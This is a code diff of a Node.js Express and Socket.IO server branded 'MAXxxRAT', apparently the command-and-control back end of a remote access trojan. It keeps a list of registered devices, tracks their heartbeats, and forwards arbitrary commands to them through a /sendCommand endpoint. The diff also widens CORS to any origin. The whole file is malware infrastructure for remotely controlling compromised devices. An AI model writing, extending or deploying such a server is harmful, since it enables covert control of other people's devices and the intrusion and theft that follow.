@@ -8,71 +8,59 @@ const app = express();
 const server = http.createServer(app);
 
 const io = new Server(server, {
-  cors: { origin: "*", methods: ["GET", "POST"] }
+  cors: {
+    origin: "*",
+    methods: ["GET", "POST"],
+    allowedHeaders: ["Content-Type"]
+  }
 });
+
+app.use(express.json());
 
 const PORT = process.env.PORT || 5000;
 const devices = new Map();
 
-app.use(express.json());
+// CORS Fix for Fetch
+app.use((req, res, next) => {
+  res.header("Access-Control-Allow-Origin", "*");
+  res.header("Access-Control-Allow-Methods", "GET, POST");
+  res.header("Access-Control-Allow-Headers", "Content-Type");
+  next();
+});
 
-app.get('/', (req, res) => res.send('MAXxxRAT Server Running'));
+app.get('/', (req, res) => res.send('MAXxxRAT Running'));
 
 io.on('connection', (socket) => {
-  console.log('New Socket:', socket.id);
+  console.log('Client connected');
 
   socket.on('register_device', (data) => {
     const id = data.device_id || uuidv4();
-    devices.set(id, {
-      id: id,
-      model: data.model || 'Unknown',
-      version: data.version || 'Unknown',
-      socket_id: socket.id,
-      last_seen: moment().format(),
-      status: 'online'
-    });
-    socket.device_id = id;
-    console.log(`✅ Device Registered: ${id}`);
-    
-    // Force broadcast to all admins
+    devices.set(id, { ...data, id, socket_id: socket.id, last_seen: moment().format() });
     io.emit('devices_update', Array.from(devices.values()));
   });
 
   socket.on('heartbeat', (data) => {
-    if (data.device_id && devices.has(data.device_id)) {
-      const dev = devices.get(data.device_id);
-      dev.last_seen = moment().format();
-      dev.socket_id = socket.id;
-      io.emit('devices_update', Array.from(devices.values()));
+    if (devices.has(data.device_id)) {
+      devices.get(data.device_id).last_seen = moment().format();
     }
   });
-
-  socket.on('disconnect', () => {
-    console.log('Device disconnected');
-  });
 });
 
-// Send Command
 app.post('/sendCommand', (req, res) => {
   const { device_id, command, args = {} } = req.body;
-  console.log(`Command Request → ${command} for ${device_id}`);
+  console.log(`Command: ${command} for ${device_id}`);
 
-  if (!devices.has(device_id)) {
-    return res.json({ status: 'error', message: 'Device not found' });
-  }
+  if (!devices.has(device_id)) return res.json({status: 'error'});
 
   const cmdId = uuidv4();
-  const newCmd = { id: cmdId, device_id, command, args, status: 'pending' };
+  const cmd = { id: cmdId, device_id, command, args };
 
   const dev = devices.get(device_id);
-  if (dev && dev.socket_id) {
-    io.to(dev.socket_id).emit('new_command', newCmd);
-    console.log(`✅ Command Sent to Device`);
+  if (dev.socket_id) {
+    io.to(dev.socket_id).emit('new_command', cmd);
   }
 
-  res.json({ status: 'success' });
+  res.json({status: 'success'});
 });
 
-server.listen(PORT, () => {
-  console.log(`MAXxxRAT Server Running on ${PORT}`);
-});
+server.listen(PORT, () => console.log(`Server running on ${PORT}`));
